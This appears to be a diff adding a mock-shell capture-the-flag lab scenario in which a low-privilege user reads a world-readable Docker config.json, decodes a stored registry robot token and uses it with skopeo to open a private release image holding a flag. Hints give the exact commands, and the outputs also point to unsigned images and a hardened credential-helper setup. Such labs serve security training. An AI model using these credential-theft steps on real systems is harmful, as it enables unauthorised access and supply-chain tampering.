@@ -1,0 +1,128 @@
+{
+  "hostname": "build-02",
+  "prompt": "assessor@build-02:~$ ",
+  "boot": [
+    "[lab] ssh assessor@10.20.4.22 (build-02, Ubuntu 24.04, Docker Engine 29.1.3, CI runner as user ci)",
+    "[lab] account: assessor (no sudo, not in the docker group); skopeo, jq and cosign are installed",
+    "[lab] host shell ready (mock mode)"
+  ],
+  "hints": [
+    "The pipelines run as `ci` and push to `registry.acme.internal`. Where does `docker login` save a login for that user?",
+    "Look in `/home/ci/.docker/`. Is the config file readable by you? Does it name a `credsStore` or `credHelpers`?",
+    "An `auth` value is base64 of `user:token`. Decode it with `base64 -d`.",
+    "Anonymous `skopeo inspect` of the private image is refused. Pass the decoded robot account and token with `--creds 'user:token'` (single quotes: the name contains a `$`).",
+    "Exact command: skopeo inspect --creds 'robot$release+pusher:hR7vQ2mXk9LpT4eWz8NcB1sYdF6uJ3aG' docker://registry.acme.internal/release/payments-api:1.8.2"
+  ],
+  "commands": [
+    {
+      "cmd": [
+        "id",
+        "whoami"
+      ],
+      "out": "uid=1002(assessor) gid=1002(assessor) groups=1002(assessor)\n\nAn ordinary user: no sudo, not in the docker group."
+    },
+    {
+      "cmd": [
+        "ls -la /home/*/.docker",
+        "ls -la /home/*/.docker/",
+        "ls -l /home/*/.docker",
+        "ls -l /home/*/.docker/"
+      ],
+      "out": "ls: cannot open directory '/home/release-bot/.docker': Permission denied\n/home/ci/.docker:\ntotal 16\ndrwxr-xr-x 3 ci ci 4096 Nov 30 09:12 .\ndrwxr-xr-x 9 ci ci 4096 Dec 21 18:40 ..\ndrwxr-xr-x 3 ci ci 4096 Nov 30 09:12 buildx\n-rw-r--r-- 1 ci ci  176 Dec 21 18:41 config.json\n\n(release-bot's folder is closed to you. ci's config.json is -rw-r--r--: every local user can read it.)"
+    },
+    {
+      "cmd": [
+        "ls -la /home/ci/.docker",
+        "ls -la /home/ci/.docker/",
+        "ls -l /home/ci/.docker",
+        "ls -l /home/ci/.docker/"
+      ],
+      "out": "total 16\ndrwxr-xr-x 3 ci ci 4096 Nov 30 09:12 .\ndrwxr-xr-x 9 ci ci 4096 Dec 21 18:40 ..\ndrwxr-xr-x 3 ci ci 4096 Nov 30 09:12 buildx\n-rw-r--r-- 1 ci ci  176 Dec 21 18:41 config.json\n\n(-rw-r--r--: every local user can read this file.)"
+    },
+    {
+      "cmd": [
+        "cat /home/ci/.docker/config.json",
+        "jq . /home/ci/.docker/config.json"
+      ],
+      "out": "{\n  \"auths\": {\n    \"registry.acme.internal\": {\n      \"auth\": \"cm9ib3QkcmVsZWFzZStwdXNoZXI6aFI3dlEybVhrOUxwVDRlV3o4TmNCMXNZZEY2dUozYUc=\"\n    }\n  }\n}\n\n(No \"credsStore\" and no \"credHelpers\": the login itself is in this file.)"
+    },
+    {
+      "cmd": [
+        "jq '{credsStore, credHelpers, auths}' /home/ci/.docker/config.json"
+      ],
+      "out": "{\n  \"credsStore\": null,\n  \"credHelpers\": null,\n  \"auths\": {\n    \"registry.acme.internal\": {\n      \"auth\": \"cm9ib3QkcmVsZWFzZStwdXNoZXI6aFI3dlEybVhrOUxwVDRlV3o4TmNCMXNZZEY2dUozYUc=\"\n    }\n  }\n}"
+    },
+    {
+      "cmd": [
+        "echo cm9ib3QkcmVsZWFzZStwdXNoZXI6aFI3dlEybVhrOUxwVDRlV3o4TmNCMXNZZEY2dUozYUc= | base64 -d",
+        "echo 'cm9ib3QkcmVsZWFzZStwdXNoZXI6aFI3dlEybVhrOUxwVDRlV3o4TmNCMXNZZEY2dUozYUc=' | base64 -d",
+        "echo \"cm9ib3QkcmVsZWFzZStwdXNoZXI6aFI3dlEybVhrOUxwVDRlV3o4TmNCMXNZZEY2dUozYUc=\" | base64 -d",
+        "echo cm9ib3QkcmVsZWFzZStwdXNoZXI6aFI3dlEybVhrOUxwVDRlV3o4TmNCMXNZZEY2dUozYUc= | base64 --decode",
+        "jq -r '.auths[].auth' /home/ci/.docker/config.json | base64 -d",
+        "jq -r '.auths[\"registry.acme.internal\"].auth' /home/ci/.docker/config.json | base64 -d"
+      ],
+      "out": "robot$release+pusher:hR7vQ2mXk9LpT4eWz8NcB1sYdF6uJ3aG\n\n(Username `robot$release+pusher`: a Harbor robot account for the `release` project, by its name a push account. Everything after the colon is its token.)"
+    },
+    {
+      "cmd": [
+        "skopeo inspect docker://registry.acme.internal/release/payments-api:1.8.2"
+      ],
+      "out": "FATA[0000] Error parsing image name \"docker://registry.acme.internal/release/payments-api:1.8.2\": reading manifest 1.8.2 in registry.acme.internal/release/payments-api: unauthorized: unauthorized to access repository: release/payments-api, action: pull: unauthorized to access repository: release/payments-api, action: pull\n\n(The release project is private: anonymous pulls are refused.)"
+    },
+    {
+      "cmd": [
+        "skopeo inspect --creds 'robot$release+pusher:hR7vQ2mXk9LpT4eWz8NcB1sYdF6uJ3aG' docker://registry.acme.internal/release/payments-api:1.8.2",
+        "skopeo inspect --creds \"robot\\$release+pusher:hR7vQ2mXk9LpT4eWz8NcB1sYdF6uJ3aG\" docker://registry.acme.internal/release/payments-api:1.8.2"
+      ],
+      "out": "{\n    \"Name\": \"registry.acme.internal/release/payments-api\",\n    \"Digest\": \"sha256:4b7e0c2a9d51f38e6a0b2c7d9e14f5a8b3c6d0e2f4a7b9c1d3e5f708192a3b4c\",\n    \"RepoTags\": [\n        \"1.8.0\",\n        \"1.8.1\",\n        \"1.8.2\",\n        \"latest\"\n    ],\n    \"Created\": \"2026-12-19T16:22:41.118204771Z\",\n    \"DockerVersion\": \"\",\n    \"Labels\": {\n        \"org.opencontainers.image.source\": \"https://git.acme.internal/payments/payments-api\",\n        \"org.opencontainers.image.version\": \"1.8.2\",\n        \"internal.acme.release-audit\": \"CSL{robot-tokens-belong-in-a-helper}\"\n    },\n    \"Architecture\": \"amd64\",\n    \"Os\": \"linux\",\n    \"Layers\": [\n        \"sha256:2d35ebdb57d9971fea0cac1582aa78935adf8058b2cc32db163c98822e5dfa1b\",\n        \"sha256:9f0a1c33e27b4d8a5c6e7f8091a2b3c4d5e6f708192a3b4c5d6e7f8091a2b3c4\"\n    ],\n    \"Env\": [\n        \"PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\"\n    ]\n}\n\n(The stolen robot login opens the private release image. The audit label holds the flag. With push rights the same login could also replace `1.8.2`.)"
+    },
+    {
+      "cmd": [
+        "cosign verify --key /etc/cosign/release.pub registry.acme.internal/release/payments-api:1.8.2"
+      ],
+      "out": "Error: no signatures found\nmain.go:69: error during command execution: no signatures found\n\n(Release images are not signed, so nothing downstream could tell a replaced 1.8.2 from the real one.)"
+    },
+    {
+      "cmd": [
+        "grep -rn FROM /srv/ci/*/Dockerfile",
+        "grep -rn \"FROM \" /srv/ci/*/Dockerfile",
+        "grep -rn 'FROM ' /srv/ci/*/Dockerfile"
+      ],
+      "out": "/srv/ci/payments-api/Dockerfile:1:FROM registry.acme.internal/base/python:3.12-slim\n/srv/ci/ledger-worker/Dockerfile:1:FROM registry.acme.internal/base/python:3.12-slim\n/srv/ci/web-frontend/Dockerfile:1:FROM registry.acme.internal/base/node:22-alpine\n\n(Every base image is pulled by tag, none by digest.)"
+    },
+    {
+      "cmd": [
+        "cat /home/release-bot/.docker/config.json"
+      ],
+      "out": "cat: /home/release-bot/.docker/config.json: Permission denied\n\n(The folder is mode 700. The admin left a copy of this account's config in /srv/ci/docs/ as a template.)"
+    },
+    {
+      "cmd": [
+        "cat /srv/ci/docs/release-bot-config.json",
+        "jq . /srv/ci/docs/release-bot-config.json"
+      ],
+      "out": "{\n  \"auths\": {\n    \"registry.acme.internal\": {}\n  },\n  \"credsStore\": \"pass\"\n}\n\n(The hardened pattern: `credsStore` sends the login to the `pass` helper, and `auths` only records that a login exists. Copying this file gives an attacker nothing.)"
+    },
+    {
+      "cmd": [
+        "ls /srv/ci/docs",
+        "ls -l /srv/ci/docs",
+        "ls /srv/ci/docs/"
+      ],
+      "out": "release-bot-config.json  runner-setup.md"
+    },
+    {
+      "cmd": [
+        "docker ps",
+        "docker images"
+      ],
+      "out": "permission denied while trying to connect to the docker API at unix:///var/run/docker.sock\n\n(You are not in the docker group. You don't need the daemon: the credential is in a file.)"
+    },
+    {
+      "cmd": [
+        "sudo -l"
+      ],
+      "out": "Sorry, user assessor may not run sudo on build-02."
+    }
+  ]
+}
